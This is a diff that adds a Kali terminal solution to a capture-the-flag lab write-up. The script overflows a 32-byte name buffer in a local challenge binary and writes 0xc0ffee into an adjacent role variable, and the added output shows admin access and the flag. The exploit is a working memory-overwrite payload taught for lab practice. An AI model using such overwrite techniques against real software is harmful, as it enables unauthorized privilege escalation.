@@ -106,6 +106,36 @@ FLAG{neighbours_share_memory}
 
 **Why it works:** byte 32 onward of the input lands in `role`, and `p32` writes 0xc0ffee in little-endian order.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s02 -->
+_File: `challenges/pwn/scripts/lab/solves/s02_variable_overwrite.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 02 Variable overwrite from a Kali terminal: 32 bytes of name, then 0xc0ffee little-endian (printf escapes).
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+cd ../public/02
+printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\xee\xff\xc0\x00\n' | ./chall | tee /tmp/o02
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/o02 | head -1)"
+```
+<!-- END demo-kali s02 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s02 -->
+```text
+$ bash solves/s02_variable_overwrite.sh
+Username: role = 0x00c0ffee
+Welcome, admin.
+FLAG{neighbours_share_memory}
+
+[+] FLAG: FLAG{neighbours_share_memory}
+```
+<!-- END demo-kali-output s02 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
